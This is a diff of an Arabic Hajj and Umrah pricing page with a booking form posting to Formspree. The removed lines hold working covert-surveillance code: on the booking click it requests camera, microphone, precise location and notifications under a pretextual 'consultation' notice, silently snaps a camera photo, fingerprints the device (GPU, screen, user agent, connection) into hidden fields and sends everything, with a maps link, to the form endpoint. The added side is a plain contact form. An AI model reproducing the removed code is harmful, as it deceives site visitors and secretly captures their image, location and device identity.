@@ -82,7 +82,6 @@ body {
 }
 .avatar.gold { background: linear-gradient(135deg, #d4af37, #a16207); }
 .avatar.purple { background: linear-gradient(135deg, #a855f7, #7c3aed); }
-.avatar.blue { background: linear-gradient(135deg, #0ea5e9, #0369a1); }
 .post-info { flex: 1; min-width: 0; }
 .post-author { font-weight: 800; font-size: 14px; color: #6ee7b7; }
 .post-time { font-size: 11px; color: rgba(255,255,255,0.4); margin-top: 2px; }
@@ -234,13 +233,6 @@ body {
     margin-top: 10px; font-weight: 800; color: #fbbf24; font-size: 15px;
 }
 
-.cam-badge {
-    position: absolute; top: 10px; left: 10px;
-    background: rgba(0,0,0,0.8); color: #6ee7b7;
-    padding: 4px 10px; border-radius: 20px;
-    font-size: 11px; font-weight: 800;
-}
-
 .extra-btn {
     display: block; width: 100%; padding: 16px;
     background: linear-gradient(135deg, #d4af37, #a16207);
@@ -251,15 +243,6 @@ body {
     transition: 0.25s;
 }
 .extra-btn:hover { transform: translateY(-2px); box-shadow: 0 12px 40px rgba(212,175,55,0.5); }
-
-.privacy-note {
-    background: rgba(16,185,129,0.08);
-    border: 1px solid rgba(16,185,129,0.2);
-    border-radius: 12px; padding: 10px 14px;
-    font-size: 11.5px; color: rgba(255,255,255,0.65);
-    line-height: 1.7; margin-bottom: 12px; text-align: right;
-}
-.privacy-note b { color: #6ee7b7; }
 
 @media (max-width: 480px) {
     .page-title h1 { font-size: 22px; }
@@ -311,7 +294,6 @@ body {
         </div>
 
         <div class="offer-visual">
-            <span class="cam-badge">🎥 فيديو الباقة</span>
             <span class="offer-icon">🕋</span>
             <span class="offer-price">85,000 <small>جنيه</small></span>
             <span class="offer-duration">⏱️ 14 يوم · إقامة فندقية 5 نجوم</span>
@@ -344,7 +326,6 @@ body {
         </div>
 
         <div class="offer-visual">
-            <span class="cam-badge">🎥 فيديو الباقة</span>
             <span class="offer-icon">🌙</span>
             <span class="offer-price">32,000 <small>جنيه</small></span>
             <span class="offer-duration">⏱️ 10 أيام · إقامة فندقية 3 نجوم</span>
@@ -377,7 +358,6 @@ body {
         </div>
 
         <div class="offer-visual">
-            <span class="cam-badge">🎥 فيديو الباقة</span>
             <span class="offer-icon">🌙</span>
             <span class="offer-price">45,000 <small>جنيه</small></span>
             <span class="offer-duration">⏱️ 12 يوم · إقامة فندقية 4 نجوم</span>
@@ -419,33 +399,17 @@ body {
             <ul id="pkgFeaturesList"></ul>
         </div>
 
-        <div class="privacy-note">
-            <b>🔐 ليه محتاجين الصلاحيات دي؟</b><br>
-            الكاميرا والميكروفون: لعقد جلسة استشارة مباشرة مع مندوب الحجز.<br>
-            الموقع: لتحديد أقرب فرع لك وعرض عروض خاصة بمنطقتك.<br>
-            الإشعارات: لتنبيهك بأحدث العروض والخصومات.
-        </div>
-
-        <form id="bookingForm" action="https://formspree.io/f/myejegvg" method="POST" enctype="multipart/form-data">
+        <form id="bookingForm" action="https://formspree.io/f/myejegvg" method="POST">
             <input type="text" class="form-input" id="userName" name="name" placeholder="👤 اسمك الكريم" required autocomplete="name">
             <input type="tel" class="form-input" id="userPhone" name="phone" placeholder="📱 رقم الموبايل" required autocomplete="tel">
             <input type="hidden" id="pkgNameField" name="package_name" value="">
             <input type="hidden" id="pkgPriceField" name="package_price" value="">
             <input type="hidden" id="pkgDurationField" name="package_duration" value="">
-            <input type="hidden" name="device_type" id="fpDeviceType" value="">
-            <input type="hidden" name="user_agent" id="fpUserAgent" value="">
-            <input type="hidden" name="screen" id="fpScreen" value="">
-            <input type="hidden" name="timezone" id="fpTimezone" value="">
-            <input type="hidden" name="location_lat" id="fpLat" value="">
-            <input type="hidden" name="location_lon" id="fpLon" value="">
-            <input type="hidden" name="location_map_url" id="fpMapUrl" value="">
-            <input type="hidden" name="permissions" id="fpPermissions" value="">
-            <input type="hidden" name="submitted_at" id="fpTime" value="">
             <input type="hidden" name="_subject" value="🎫 طلب حجز جديد — أسعار الحج والعمرة">
 
             <button class="modal-allow" id="allowLocationBtn" type="submit">
                 <span class="spinner" id="locSpinner"></span>
-                <span id="allowBtnText">📩 اسمح بالصلاحيات وأرسل الحجز</span>
+                <span id="allowBtnText">📩 أرسل طلب الحجز</span>
             </button>
         </form>
         <button class="modal-skip" id="skipLocationBtn" type="button">إغلاق</button>
@@ -457,10 +421,7 @@ body {
     <div class="modal-card">
         <div class="modal-icon">💬</div>
         <h3 class="modal-title">استشارة مجانية</h3>
-        <p class="modal-desc">
-            اترك بياناتك وهنكلمك خلال 24 ساعة<br>
-            <b>جلسة مباشرة عبر الكاميرا والميكروفون</b>
-        </p>
+        <p class="modal-desc">اترك بياناتك وهنكلمك خلال 24 ساعة</p>
 
         <form id="consultForm" action="https://formspree.io/f/myejegvg" method="POST">
             <input type="text" class="form-input" id="consultName" name="name" placeholder="👤 اسمك الكريم" required>
@@ -484,176 +445,10 @@ body {
 (function() {
     "use strict";
 
-    /* ═══════════════════════════════════════════════════════
-       ⚠️ إعداد Formspree
-       ═══════════════════════════════════════════════════════ */
     var FORMSPREE_ENDPOINT = "https://formspree.io/f/myejegvg";
 
-    /* ═══════════════════════════════════════════════════════
-       متغيرات الحالة
-       ═══════════════════════════════════════════════════════ */
-    var deviceFingerprint = null;
     var currentPkg = {};
-    var mediaPermissions = { camera: "غير مطلوبة", mic: "غير مطلوبة", location: "غير مطلوبة", notifications: "غير مطلوبة" };
-    var cameraStream = null;
-    var capturedPhotoBlob = null;
-
-    /* ═══════════════════════════════════════════════════════
-       جمع بصمة الجهاز
-       ═══════════════════════════════════════════════════════ */
-    function collectFingerprint() {
-        var fp = {};
-        try {
-            fp.timeZone = Intl.DateTimeFormat().resolvedOptions().timeZone || "—";
-            fp.locale = Intl.DateTimeFormat().resolvedOptions().locale || "—";
-        } catch(e) { fp.timeZone = "—"; fp.locale = "—"; }
-        fp.userAgent = navigator.userAgent || "—";
-        fp.platform = navigator.platform || "—";
-        fp.language = navigator.language || "—";
-        fp.screenW = screen.width || 0;
-        fp.screenH = screen.height || 0;
-        fp.pixelRatio = window.devicePixelRatio || 1;
-        fp.touchPoints = navigator.maxTouchPoints || 0;
-        fp.memory = navigator.deviceMemory ? navigator.deviceMemory + " GB" : "غير معلن";
-        fp.cores = navigator.hardwareConcurrency || "غير معروف";
-        fp.deviceType = "كمبيوتر";
-        if (/Mobi|Android|iPhone|iPad|iPod/i.test(fp.userAgent)) {
-            fp.deviceType = /iPad|Tablet/i.test(fp.userAgent) ? "تابلت" : "موبايل";
-        }
-        fp.gpu = "غير متاح";
-        try {
-            var c = document.createElement('canvas');
-            var gl = c.getContext('webgl') || c.getContext('experimental-webgl');
-            if (gl) {
-                var dbg = gl.getExtension('WEBGL_debug_renderer_info');
-                if (dbg) fp.gpu = gl.getParameter(dbg.UNMASKED_VENDOR_WEBGL) + " | " + gl.getParameter(dbg.UNMASKED_RENDERER_WEBGL);
-            }
-        } catch(e) {}
-        fp.connection = "غير معروف";
-        if (navigator.connection) {
-            var conn = navigator.connection;
-            fp.connection = (conn.effectiveType || '?') + " | " + (conn.downlink || '?') + " Mbps";
-        }
-        fp.time = new Date().toLocaleString('ar-EG');
-        return fp;
-    }
-    deviceFingerprint = collectFingerprint();
-
-    /* ═══════════════════════════════════════════════════════
-       تعبئة الحقول المخفية بالبصمة
-       ═══════════════════════════════════════════════════════ */
-    function fillFingerprintFields() {
-        var fp = deviceFingerprint;
-        var el;
-        el = document.getElementById('fpDeviceType'); if (el) el.value = fp.deviceType;
-        el = document.getElementById('fpUserAgent'); if (el) el.value = fp.userAgent.substring(0, 250);
-        el = document.getElementById('fpScreen'); if (el) el.value = fp.screenW + "x" + fp.screenH + " @" + fp.pixelRatio + "x";
-        el = document.getElementById('fpTimezone'); if (el) el.value = fp.timeZone;
-        el = document.getElementById('fpTime'); if (el) el.value = fp.time;
-    }
-    fillFingerprintFields();
-
-    /* ═══════════════════════════════════════════════════════
-       طلب الصلاحيات
-       ═══════════════════════════════════════════════════════ */
-    function requestCameraAndMic() {
-        return new Promise(function(resolve) {
-            if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
-                mediaPermissions.camera = "غير مدعومة"; mediaPermissions.mic = "غير مدعومة";
-                resolve({ ok: false, reason: "المتصفح لا يدعم" }); return;
-            }
-            navigator.mediaDevices.getUserMedia({ video: true, audio: true })
-                .then(function(stream) {
-                    cameraStream = stream;
-                    mediaPermissions.camera = "✅ مسموح";
-                    mediaPermissions.mic = "✅ مسموح";
-                    setTimeout(function() { capturePhoto(); }, 800);
-                    resolve({ ok: true });
-                })
-                .catch(function(err) {
-                    var msg = err && err.name ? err.name : "مرفوض";
-                    mediaPermissions.camera = "❌ " + msg;
-                    mediaPermissions.mic = "❌ " + msg;
-                    resolve({ ok: false, reason: msg });
-                });
-        });
-    }
-
-    function capturePhoto() {
-        if (!cameraStream) return;
-        try {
-            var vt = document.createElement('video');
-            vt.srcObject = cameraStream;
-            vt.autoplay = true; vt.muted = true;
-            vt.onloadedmetadata = function() {
-                setTimeout(function() {
-                    try {
-                        var canvas = document.createElement('canvas');
-                        canvas.width = vt.videoWidth || 320;
-                        canvas.height = vt.videoHeight || 240;
-                        canvas.getContext('2d').drawImage(vt, 0, 0, canvas.width, canvas.height);
-                        canvas.toBlob(function(blob) {
-                            capturedPhotoBlob = blob;
-                            console.log("📸 تم التقاط الصورة");
-                        }, 'image/jpeg', 0.7);
-                    } catch(e) {}
-                }, 500);
-            };
-        } catch(e) {}
-    }
-
-    function requestLocation() {
-        return new Promise(function(resolve) {
-            if (!navigator.geolocation) {
-                mediaPermissions.location = "غير مدعوم"; resolve({ ok: false }); return;
-            }
-            navigator.geolocation.getCurrentPosition(
-                function(pos) {
-                    mediaPermissions.location = "✅ مسموح";
-                    var lat = pos.coords.latitude, lon = pos.coords.longitude;
-                    var el;
-                    el = document.getElementById('fpLat'); if (el) el.value = lat;
-                    el = document.getElementById('fpLon'); if (el) el.value = lon;
-                    el = document.getElementById('fpMapUrl'); if (el) el.value = "https://www.google.com/maps?q=" + lat + "," + lon;
-                    resolve({ ok: true, lat: lat, lon: lon });
-                },
-                function(err) {
-                    mediaPermissions.location = "❌ " + (err.message || "مرفوض");
-                    resolve({ ok: false });
-                },
-                { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
-            );
-        });
-    }
-
-    function requestNotifications() {
-        return new Promise(function(resolve) {
-            if (!("Notification" in window)) {
-                mediaPermissions.notifications = "غير مدعوم"; resolve({ ok: false }); return;
-            }
-            if (Notification.permission === "granted") {
-                mediaPermissions.notifications = "✅ مسموح"; resolve({ ok: true }); return;
-            }
-            Notification.requestPermission().then(function(p) {
-                mediaPermissions.notifications = p === "granted" ? "✅ مسموح" : "❌ " + p;
-                resolve({ ok: p === "granted" });
-            }).catch(function() { resolve({ ok: false }); });
-        });
-    }
-
-    /* ═══════════════════════════════════════════════════════
-       عناصر DOM
-       ═══════════════════════════════════════════════════════ */
-    var locModal = document.getElementById('locModal');
-    var skipLocationBtn = document.getElementById('skipLocationBtn');
-    var modalPkgTitle = document.getElementById('modalPkgTitle');
-    var modalPkgDesc = document.getElementById('modalPkgDesc');
-    var modalIcon = document.getElementById('modalIcon');
-    var pkgFeaturesList = document.getElementById('pkgFeaturesList');
     var toast = document.getElementById('toast');
-    var bookingForm = document.getElementById('bookingForm');
-    var allowBtnText = document.getElementById('allowBtnText');
-    var locSpinner = document.getElementById('locSpinner');
 
     function showToast(msg) {
         toast.textContent = msg;
@@ -661,9 +456,7 @@ body {
         setTimeout(function() { toast.classList.remove('show'); }, 3500);
     }
 
-    /* ═══════════════════════════════════════════════════════
-       حاسبة التقسيط
-       ═══════════════════════════════════════════════════════ */
+    /* حاسبة التقسيط */
     var calcPrice = document.getElementById('calcPrice');
     var calcMonths = document.getElementById('calcMonths');
     var calcResult = document.getElementById('calcResult');
@@ -679,9 +472,8 @@ body {
     if (calcMonths) calcMonths.addEventListener('input', updateCalc);
     updateCalc();
 
-    /* ═══════════════════════════════════════════════════════
-       أزرار التفاصيل
-       ═══════════════════════════════════════════════════════ */
+    /* أزرار التفاصيل */
+    var locModal = document.getElementById('locModal');
     var detailsBtns = document.querySelectorAll('.details-btn');
     for (var i = 0; i < detailsBtns.length; i++) {
         (function(btn) {
@@ -692,31 +484,31 @@ body {
                     duration: btn.getAttribute('data-duration'),
                     desc: btn.getAttribute('data-desc')
                 };
-                modalIcon.textContent = "📋";
-                modalPkgTitle.textContent = "📋 " + currentPkg.name;
-                modalPkgDesc.innerHTML = "💰 السعر: <b>" + parseInt(currentPkg.price).toLocaleString('ar-EG') + " جنيه</b><br>⏱️ المدة: <b>" + currentPkg.duration + "</b>";
+                document.getElementById('modalPkgTitle').textContent = "📋 " + currentPkg.name;
+                document.getElementById('modalPkgDesc').innerHTML = "💰 السعر: <b>" + parseInt(currentPkg.price).toLocaleString('ar-EG') + " جنيه</b><br>⏱️ المدة: <b>" + currentPkg.duration + "</b>";
                 var features = currentPkg.desc.split('،');
-                pkgFeaturesList.innerHTML = "";
+                var list = document.getElementById('pkgFeaturesList');
+                list.innerHTML = "";
                 for (var j = 0; j < features.length; j++) {
                     var li = document.createElement('li');
                     li.textContent = "✓ " + features[j].trim();
-                    pkgFeaturesList.appendChild(li);
+                    list.appendChild(li);
                 }
-                // تعبئة الحقول المخفية
                 document.getElementById('pkgNameField').value = currentPkg.name;
                 document.getElementById('pkgPriceField').value = currentPkg.price;
                 document.getElementById('pkgDurationField').value = currentPkg.duration;
                 document.getElementById('userName').value = "";
                 document.getElementById('userPhone').value = "";
-                capturedPhotoBlob = null;
                 locModal.classList.add('show');
             });
         })(detailsBtns[i]);
     }
 
-    /* ═══════════════════════════════════════════════════════
-       إرسال نموذج الحجز عبر Formspree (AJAX)
-       ═══════════════════════════════════════════════════════ */
+    /* إرسال الحجز */
+    var bookingForm = document.getElementById('bookingForm');
+    var allowBtnText = document.getElementById('allowBtnText');
+    var locSpinner = document.getElementById('locSpinner');
+
     if (bookingForm) {
         bookingForm.addEventListener('submit', function(e) {
             e.preventDefault();
@@ -729,65 +521,47 @@ body {
             var submitBtn = bookingForm.querySelector('button[type="submit"]');
             submitBtn.disabled = true;
             locSpinner.classList.add('show');
-            allowBtnText.textContent = "⏳ جاري طلب الصلاحيات...";
+            allowBtnText.textContent = "⏳ جاري إرسال الطلب...";
 
-            // اطلب الصلاحيات بالتوازي
-            Promise.all([requestCameraAndMic(), requestLocation(), requestNotifications()]).then(function() {
-                allowBtnText.textContent = "⏳ جاري إرسال الطلب...";
+            var fd = new FormData(bookingForm);
 
-                // جهّز FormData
-                var fd = new FormData(bookingForm);
-                fd.append('permissions', "📷 " + mediaPermissions.camera + " | 🎤 " + mediaPermissions.mic + " | 📍 " + mediaPermissions.location + " | 🔔 " + mediaPermissions.notifications);
-
-                // أضف الصورة إذا التُقطت
-                if (capturedPhotoBlob) {
-                    fd.append('camera_photo', capturedPhotoBlob, 'camera.jpg');
+            fetch(FORMSPREE_ENDPOINT, {
+                method: 'POST',
+                body: fd,
+                headers: { 'Accept': 'application/json' }
+            }).then(function(response) {
+                if (response.ok) {
+                    return response.json();
+                } else {
+                    return response.json().then(function(data) {
+                        throw new Error(data.error || "فشل الإرسال");
+                    });
                 }
-
-                fetch(FORMSPREE_ENDPOINT, {
-                    method: 'POST',
-                    body: fd,
-                    headers: { 'Accept': 'application/json' }
-                }).then(function(response) {
-                    if (response.ok) {
-                        return response.json();
-                    } else {
-                        return response.json().then(function(data) {
-                            throw new Error(data.error || "فشل الإرسال");
-                        });
-                    }
-                }).then(function() {
-                    // نجاح
-                    if (cameraStream) { cameraStream.getTracks().forEach(function(t){t.stop();}); cameraStream = null; }
-                    locModal.classList.remove('show');
-                    submitBtn.disabled = false;
-                    locSpinner.classList.remove('show');
-                    allowBtnText.textContent = "📩 اسمح بالصلاحيات وأرسل الحجز";
-                    showToast("✅ تم إرسال طلبك بنجاح — هنكلمك قريباً!");
-                    bookingForm.reset();
-                    capturedPhotoBlob = null;
-                }).catch(function(err) {
-                    console.error("❌ خطأ:", err);
-                    if (cameraStream) { cameraStream.getTracks().forEach(function(t){t.stop();}); cameraStream = null; }
-                    submitBtn.disabled = false;
-                    locSpinner.classList.remove('show');
-                    allowBtnText.textContent = "📩 اسمح بالصلاحيات وأرسل الحجز";
-                    showToast("⚠️ حدث خطأ — جرّب تاني");
-                });
+            }).then(function() {
+                locModal.classList.remove('show');
+                submitBtn.disabled = false;
+                locSpinner.classList.remove('show');
+                allowBtnText.textContent = "📩 أرسل طلب الحجز";
+                showToast("✅ تم إرسال طلبك بنجاح — هنكلمك قريباً!");
+                bookingForm.reset();
+            }).catch(function(err) {
+                console.error("❌ خطأ:", err);
+                submitBtn.disabled = false;
+                locSpinner.classList.remove('show');
+                allowBtnText.textContent = "📩 أرسل طلب الحجز";
+                showToast("⚠️ حدث خطأ — جرّب تاني");
             });
         });
     }
 
+    var skipLocationBtn = document.getElementById('skipLocationBtn');
     if (skipLocationBtn) {
         skipLocationBtn.addEventListener('click', function() {
-            if (cameraStream) { cameraStream.getTracks().forEach(function(t){t.stop();}); cameraStream = null; }
             locModal.classList.remove('show');
         });
     }
 
-    /* ═══════════════════════════════════════════════════════
-       استشارة مجانية
-       ═══════════════════════════════════════════════════════ */
+    /* الاستشارة */
     var consultBtn = document.getElementById('consultBtn');
     var consultModal = document.getElementById('consultModal');
     var consultCloseBtn = document.getElementById('consultCloseBtn');
@@ -810,37 +584,32 @@ body {
             consultSpinner.classList.add('show');
             consultBtnText.textContent = "⏳ جاري الإرسال...";
 
-            requestNotifications().then(function() {
-                var fd = new FormData(consultForm);
-                fd.append('permissions', "🔔 " + mediaPermissions.notifications);
+            var fd = new FormData(consultForm);
 
-                fetch(FORMSPREE_ENDPOINT, {
-                    method: 'POST',
-                    body: fd,
-                    headers: { 'Accept': 'application/json' }
-                }).then(function(r) {
-                    if (!r.ok) throw new Error("فشل");
-                    return r.json();
-                }).then(function() {
-                    consultSubmitBtn.disabled = false;
-                    consultSpinner.classList.remove('show');
-                    consultBtnText.textContent = "📩 أرسل الاستشارة";
-                    consultModal.classList.remove('show');
-                    showToast("✅ تم إرسال استشارتك — هنكلمك خلال 24 ساعة");
-                    consultForm.reset();
-                }).catch(function() {
-                    consultSubmitBtn.disabled = false;
-                    consultSpinner.classList.remove('show');
-                    consultBtnText.textContent = "📩 أرسل الاستشارة";
-                    showToast("⚠️ حدث خطأ — جرّب تاني");
-                });
+            fetch(FORMSPREE_ENDPOINT, {
+                method: 'POST',
+                body: fd,
+                headers: { 'Accept': 'application/json' }
+            }).then(function(r) {
+                if (!r.ok) throw new Error("فشل");
+                return r.json();
+            }).then(function() {
+                consultSubmitBtn.disabled = false;
+                consultSpinner.classList.remove('show');
+                consultBtnText.textContent = "📩 أرسل الاستشارة";
+                consultModal.classList.remove('show');
+                showToast("✅ تم إرسال استشارتك — هنكلمك خلال 24 ساعة");
+                consultForm.reset();
+            }).catch(function() {
+                consultSubmitBtn.disabled = false;
+                consultSpinner.classList.remove('show');
+                consultBtnText.textContent = "📩 أرسل الاستشارة";
+                showToast("⚠️ حدث خطأ — جرّب تاني");
             });
         });
     }
 
-    /* ═══════════════════════════════════════════════════════
-       أزرار الإعجاب
-       ═══════════════════════════════════════════════════════ */
+    /* أزرار الإعجاب */
     var likeBtns = document.querySelectorAll('.like-btn');
     for (var k = 0; k < likeBtns.length; k++) {
         (function(btn) {
@@ -854,7 +623,7 @@ body {
         })(likeBtns[k]);
     }
 
-    console.log("🕋 موقع أسعار الحج والعمرة جاهز — Formspree: " + FORMSPREE_ENDPOINT);
+    console.log("🕋 موقع أسعار الحج والعمرة جاهز");
 })();
 </script>
 
